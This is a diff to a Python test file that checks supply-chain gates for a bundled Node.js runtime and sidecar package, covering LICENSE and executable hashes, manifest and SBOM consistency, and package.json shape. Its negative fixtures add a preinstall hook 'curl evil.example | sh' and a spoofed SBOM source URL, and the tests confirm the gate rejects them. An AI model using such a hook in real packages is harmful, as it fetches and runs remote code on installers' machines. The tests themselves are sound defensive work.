@@ -40,6 +40,11 @@ PIN = "24.24.0"
 OFFICIAL_NODE_EXE_SHA256 = (
     "48d1892809ac34d21aed7b21b3fbf6d6a4273b34a6637215e02f2d8fcefcb38e"
 )
+# Eleventh C: official LICENSE full-text hash (from the
+# SHASUMS256-verified official distribution LICENSE).
+OFFICIAL_LICENSE_SHA256 = (
+    "0d3371e921ea91519c5fb046f169eb2fb3ac3a9cee53d06a7e87604425dc491b"
+)
 _OFFICIAL_LICENSE_HEAD = (
     "Node.js is licensed for use as follows:\n\n\"\"\"\n"
     "Copyright Node.js contributors. All rights reserved.\n")
@@ -147,6 +152,7 @@ def test_manifest_registers_official_sha256():
     assert validate_manifest(manifest) == []
     sha = manifest["node"]["official_sha256"]
     assert sha["win-x64/node.exe"] == OFFICIAL_NODE_EXE_SHA256
+    assert manifest["node"]["license_sha256"] == OFFICIAL_LICENSE_SHA256
     assert manifest["node"]["shasums_url"] == (
         f"https://nodejs.org/dist/v{PIN}/SHASUMS256.txt")
     assert manifest["bundling"]["status"] == "bundled"
@@ -195,6 +201,17 @@ def test_manifest_registers_official_sha256():
     lambda m: m.update(node="24.24.0"),
     lambda m: m["upgrade"].update(health_gate="ready"),
     lambda m: m["authority"].update(extra_owner="sidecar"),
+    # Eleventh C: LICENSE hash registration is required + 64-hex.
+    lambda m: m["node"].pop("license_sha256"),
+    lambda m: m["node"].update(license_sha256="not-a-hash"),
+    # Twelfth C: text registration fields must be non-empty
+    # strings, not silently-drifted non-string values.
+    lambda m: m["node"].update(local_gap=123),
+    lambda m: m["node"].update(sha256_note=None),
+    lambda m: m["python"].update(note=["x"]),
+    lambda m: m["bundling"].update(note=""),
+    lambda m: m["bundling"].update(node_runtime_source=42),
+    lambda m: m["sidecar"].update(npm_dependencies=["none"]),
 ])
 def test_manifest_sha256_registration_fail_closed(mutate):
     manifest = _manifest()
@@ -213,6 +230,7 @@ def test_sbom_registration_matches_manifest_hashes():
                 if c["name"] == "node")
     assert node["version"] == PIN
     assert node["official_sha256"] == _manifest()["node"]["official_sha256"]
+    assert node["license_sha256"] == OFFICIAL_LICENSE_SHA256
 
 
 # -- stage_payload node.exe hash gate ------------------------------------
@@ -245,6 +263,8 @@ def test_stage_payload_accepts_registered_hash(tmp_path, monkeypatch):
     manifest = _manifest()
     manifest["node"]["official_sha256"]["win-x64/node.exe"] = (
         hashlib.sha256(payload).hexdigest())
+    manifest["node"]["license_sha256"] = hashlib.sha256(
+        _OFFICIAL_LICENSE_HEAD.encode()).hexdigest()
     manifest_path = tmp_path / "dual-engine-manifest.json"
     manifest_path.write_text(
         json.dumps(manifest, ensure_ascii=False), encoding="utf-8")
@@ -259,6 +279,7 @@ def test_stage_payload_accepts_registered_hash(tmp_path, monkeypatch):
         if entry.get("name") == "node":
             entry["official_sha256"]["win-x64/node.exe"] = (
                 hashlib.sha256(payload).hexdigest())
+            entry["license_sha256"] = manifest["node"]["license_sha256"]
     sbom_path = tmp_path / "DUAL-ENGINE-SBOM.json"
     sbom_path.write_text(json.dumps(registration), encoding="utf-8")
     monkeypatch.setattr(
@@ -281,6 +302,7 @@ def test_windows_ci_stages_pinned_node_with_official_hash_gate():
                 / "windows-installer.yml").read_text(encoding="utf-8")
     assert 'node-version: "24.24.0"' in workflow
     assert "official_sha256" in workflow
+    assert "license_sha256" in workflow
     assert "Get-FileHash" in workflow
     assert 'node --test "sidecar/src/**/*.test.ts"' in workflow
     for entry in ("runtime-node\\node.exe", "runtime-node\\LICENSE",
@@ -345,7 +367,8 @@ def test_probe_tree_never_copies_non_exe_staging(tmp_path):
 def _minimal_sidecar(tmp_path, package_extra=None, stray=None):
     sidecar = tmp_path / "sidecar"
     (sidecar / "src").mkdir(parents=True)
-    package = {"name": "jarvis-node-sidecar", "version": "1.0.0",
+    package = {"description": "minimal sidecar fixture",
+               "name": "jarvis-node-sidecar", "version": "1.0.0",
                "private": True, "type": "module",
                "scripts": {"start": "node src/server.ts"},
                "engines": {"node": ">=24.24.0 <25"}}
@@ -418,6 +441,13 @@ def test_probe_tree_clears_stale_runtime_node(tmp_path):
     {"private": False},
     {"type": "commonjs"},
     {"scripts": {"start": "node dist/server.js"}},
+    # Twelfth C: extra scripts / unknown keys / extra engines /
+    # malformed dependency fields must fail closed, not ship.
+    {"scripts": {"start": "node src/server.ts",
+                 "preinstall": "curl evil.example | sh"}},
+    {"bin": {"jarvis-sidecar": "evil.ts"}},
+    {"engines": {"node": ">=24.24.0 <25", "npm": ">=10"}},
+    {"dependencies": 123},
 ])
 def test_stage_payload_rejects_package_identity_drift(
         tmp_path, monkeypatch, extra):
@@ -496,6 +526,8 @@ def _payload_tree(tmp_path):
     manifest = _manifest()
     manifest["node"]["official_sha256"]["win-x64/node.exe"] = \
         hashlib.sha256(exe.read_bytes()).hexdigest()
+    manifest["node"]["license_sha256"] = hashlib.sha256(
+        _OFFICIAL_LICENSE_HEAD.encode()).hexdigest()
     registration = json.loads(
         (REPO_ROOT / "compliance/DUAL-ENGINE-SBOM.json").read_text(
             encoding="utf-8"))
@@ -503,6 +535,7 @@ def _payload_tree(tmp_path):
         if entry.get("name") == "node":
             entry["official_sha256"]["win-x64/node.exe"] = \
                 manifest["node"]["official_sha256"]["win-x64/node.exe"]
+            entry["license_sha256"] = manifest["node"]["license_sha256"]
     for root in (app, source):
         (root / "packaging").mkdir(parents=True, exist_ok=True)
         (root / "packaging" / "dual-engine-manifest.json").write_text(
@@ -528,6 +561,11 @@ def test_post_assembly_gate_accepts_good_tree(tmp_path):
                  "packaging/dual_engine_payload.py")
     app, source = _payload_tree(tmp_path)
     assert gate.check_dual_engine_payload(app, source_root=source) == []
+    # Eleventh C: CRLF line endings are the same official text
+    # (win zip byte form unverified); normalized hash still passes.
+    (app / "runtime-node" / "LICENSE").write_bytes(
+        _OFFICIAL_LICENSE_HEAD.replace("\n", "\r\n").encode())
+    assert gate.check_dual_engine_payload(app, source_root=source) == []
 
 
 @pytest.mark.parametrize("mutate,needle", [
@@ -545,6 +583,23 @@ def test_post_assembly_gate_accepts_good_tree(tmp_path):
     ("sbom_drift", "SBOM node 组件"),
     ("malformed_manifest", "必须是 JSON 对象"),
     ("malformed_package", "必须是 JSON 对象"),
+    # Eleventh C: truncated LICENSE (shape head intact), duplicate
+    # SBOM component, and manifest+SBOM drifting together below
+    # the pin floor must all fail the one post-assembly gate.
+    ("truncated_license", "LICENSE SHA256"),
+    ("sbom_duplicate", "重名"),
+    ("manifest_floor_drift", "登记不合规"),
+    # Twelfth C: node_modules code, extra package scripts,
+    # malformed/drifted SBOM registration, symlinked manifest,
+    # and empty-directory residue must all fail the one gate.
+    ("node_modules_leak", "node_modules"),
+    ("package_preinstall", "scripts 应恰为"),
+    ("sbom_junk_component", "components 条目"),
+    ("sbom_node_source_drift", "SBOM node 组件"),
+    ("sbom_top_drift", "顶层键集"),
+    ("manifest_symlink", "符号链接"),
+    ("runtime_empty_dir", "子目录"),
+    ("sidecar_empty_dir", "空目录"),
 ])
 def test_post_assembly_gate_rejects_drift(tmp_path, mutate, needle):
     gate = _load("pack_dual_engine_payload9b",
@@ -594,11 +649,82 @@ def test_post_assembly_gate_rejects_drift(tmp_path, mutate, needle):
             manifest = json.loads(path.read_text(encoding="utf-8"))
             manifest["node"] = "24.24.0"
             path.write_text(json.dumps(manifest), encoding="utf-8")
+    elif mutate == "truncated_license":
+        (app / "runtime-node" / "LICENSE").write_text(
+            _OFFICIAL_LICENSE_HEAD + "truncated tail\n",
+            encoding="utf-8")
+    elif mutate == "sbom_duplicate":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            node_entry = next(
+                c for c in registration["components"]
+                if c.get("name") == "node")
+            drifted = dict(node_entry, version="24.22.1")
+            registration["components"].insert(0, drifted)
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "manifest_floor_drift":
+        for root in (app, source):
+            path = root / "packaging" / "dual-engine-manifest.json"
+            manifest = json.loads(path.read_text(encoding="utf-8"))
+            manifest["node"]["version"] = "24.22.1"
+            path.write_text(json.dumps(manifest), encoding="utf-8")
+            sbom_path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(
+                sbom_path.read_text(encoding="utf-8"))
+            for entry in registration["components"]:
+                if entry.get("name") == "node":
+                    entry["version"] = "24.22.1"
+            sbom_path.write_text(
+                json.dumps(registration), encoding="utf-8")
     elif mutate == "malformed_package":
         path = app / "sidecar" / "package.json"
         package = json.loads(path.read_text(encoding="utf-8"))
         package["scripts"] = "node src/server.ts"
         path.write_text(json.dumps(package), encoding="utf-8")
+    elif mutate == "node_modules_leak":
+        evil = app / "sidecar" / "node_modules" / "evil"
+        evil.mkdir(parents=True)
+        (evil / "index.ts").write_text(
+            "export const x = 1;", encoding="utf-8")
+    elif mutate == "package_preinstall":
+        # Source and payload drift together (byte identity holds);
+        # only the exact package shape can catch it.
+        for root in (app, source):
+            path = root / "sidecar" / "package.json"
+            package = json.loads(path.read_text(encoding="utf-8"))
+            package["scripts"]["preinstall"] = "curl evil.example | sh"
+            path.write_text(json.dumps(package), encoding="utf-8")
+    elif mutate == "sbom_junk_component":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            registration["components"] += ["evil", {"version": "9"}]
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "sbom_node_source_drift":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            for entry in registration["components"]:
+                if entry.get("name") == "node":
+                    entry["source"] = "https://evil.example/"
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "sbom_top_drift":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            registration["evil_key"] = 1
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "manifest_symlink":
+        path = app / "packaging" / "dual-engine-manifest.json"
+        elsewhere = app / "elsewhere.json"
+        elsewhere.write_bytes(path.read_bytes())
+        path.unlink()
+        path.symlink_to(elsewhere)
+    elif mutate == "runtime_empty_dir":
+        (app / "runtime-node" / "extra-dir").mkdir()
+    elif mutate == "sidecar_empty_dir":
+        (app / "sidecar" / "empty-dir").mkdir()
     problems = gate.check_dual_engine_payload(app, source_root=source)
     assert any(needle in problem for problem in problems), problems
 
